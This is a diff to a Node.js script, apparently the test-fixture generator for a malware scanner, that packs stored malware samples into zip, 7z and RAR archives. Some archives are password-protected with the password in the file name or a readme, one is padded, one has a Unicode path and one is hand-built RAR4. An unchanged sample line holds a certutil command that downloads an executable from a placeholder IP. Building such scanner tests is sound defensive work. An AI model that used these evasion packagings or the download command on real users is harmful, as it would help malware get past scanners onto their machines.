@@ -202,6 +202,7 @@ write('malware/Invoice pass 7741.zip', zip([['Invoice.exe', sample('malware/lock
 write('malware/noted.zip', zip([['read me.txt', 'Hello! The password is: Blue-Sky77.\r\n'], ['game/start.exe', sample('malware/injector.exe')]], { password: 'Blue-Sky77', strength: 1, open: ['read me.txt'] }));
 write('malware/wrapped.zip', zip([['password 5150.txt', ''], ['inner.zip', zip([['run.js', sample('evasive/update.js')]], { password: '5150' })]]));
 write('suspicious/unguessed.zip', zip([['setup.exe', sample('malware/grabber.exe')]], { password: 'Correct-Horse', strength: 3 })); // the app test knows it
+write('suspicious/inflated.zip', zip([['setup.exe', Buffer.concat([sample('malware/grabber.exe'), Buffer.alloc(80 << 20)])]]));
 write('suspicious/guessed.zip', zip([['tool.exe', sample('clean/tool.exe')]], { password: '1234' }));
 write('clean/holiday.zip', zip([['beach.jpg', sample('clean/photo.jpg')], ['plan.txt', 'Fly on Monday.']], { password: '1234', strength: 3 }));
 
@@ -262,3 +263,44 @@ write('suspicious/unreadable.js', `// Written so that the sandbox can't read it,
 @decorated class Update { accessor #x = 1; static { run(\`certutil -f http://203.0.113.7/u u.exe\`) } }
 %%% this is not JavaScript
 `);
+
+// ---------- 7z and RAR ----------
+// Made by the real programs, so fangscan is tested on what people really send. Without them the samples stay as they are.
+{
+  const { execFileSync } = require('child_process'), os = require('os');
+  const sevenZip = 'C:/Program Files/7-Zip/7z.exe', winRar = 'C:/Program Files/WinRAR/Rar.exe';
+  const make = (to, files, options) => {
+    const rar = to.endsWith('.rar'), tool = rar ? winRar : sevenZip;
+    if (!fs.existsSync(tool)) return console.log('kept as it is: ' + to);
+    const dir = fs.mkdtempSync(path.join(os.tmpdir(), 'samples-')), out = path.join(dir, 'out' + path.extname(to));
+    fs.mkdirSync(path.join(dir, 'in'));
+    for (const [name, body] of files) { fs.mkdirSync(path.dirname(path.join(dir, 'in', name)), { recursive: true }); fs.writeFileSync(path.join(dir, 'in', name), body); }
+    execFileSync(tool, rar ? ['a', '-idq', '-r', ...options, out, '.'] : ['a', '-bso0', '-bsp0', ...options, out, '.'], { cwd: path.join(dir, 'in') });
+    fs.copyFileSync(out, path.join(__dirname, to + '.sample'));
+    fs.rmSync(dir, { recursive: true });
+  };
+  const grabber = ['setup.exe', sample('malware/grabber.exe')], photo = ['beach.jpg', sample('clean/photo.jpg')], text = ['notes.txt', 'Bring sunscreen.\r\n'];
+  make('clean/photos.7z', [photo, text], []);
+  make('clean/docs.rar', [photo, text], []);
+  make('clean/private.7z', [photo, text], ['-p' + crypto.randomUUID()]);
+  make('malware/game.7z', [grabber, text], ['-mx9']);
+  make('malware/Update pass 9021.7z', [grabber, text], ['-p9021', '-mhe=on']);
+  make('malware/Crack pass 9021.rar', [grabber, text], ['-hp9021', '-s']);
+  // Windows' own unpacker leaves this one out without a word.
+  make('malware/pictures.rar', [photo, ['sommer/f\u00f6to \u65e5\u672c.jpg', sample('malware/holiday.jpg')]], []);
+  make('suspicious/locked.7z', [grabber], ['-p' + crypto.randomUUID()]);
+  make('suspicious/locked.rar', [grabber], ['-p' + crypto.randomUUID()]);
+  make('suspicious/rare.7z', [grabber], ['-m0=ppmd']);
+  // RAR 4, which today's WinRAR no longer makes: one stored file.
+  const block = (type, flags, body, data = Buffer.alloc(0)) => {
+    const head = Buffer.alloc(7);
+    head[2] = type; head.writeUInt16LE(flags, 3); head.writeUInt16LE(7 + body.length, 5);
+    const whole = Buffer.concat([head, body]);
+    whole.writeUInt16LE(zlib.crc32(whole.subarray(2)) & 0xffff);
+    return Buffer.concat([whole, data]);
+  };
+  const body = sample('malware/grabber.exe'), name = Buffer.from('tools\\setup.exe'), about = Buffer.alloc(25);
+  about.writeUInt32LE(body.length, 0); about.writeUInt32LE(body.length, 4); about[8] = 2; about.writeUInt32LE(zlib.crc32(body), 9);
+  about[17] = 20; about[18] = 0x30; about.writeUInt16LE(name.length, 19); about.writeUInt32LE(32, 21);
+  write('malware/old.rar', Buffer.concat([Buffer.from('Rar!\x1a\x07\0', 'latin1'), block(0x73, 0, Buffer.alloc(6)), block(0x74, 0x8000, Buffer.concat([about, name]), body), block(0x7b, 0x4000, Buffer.alloc(0))]));
+}
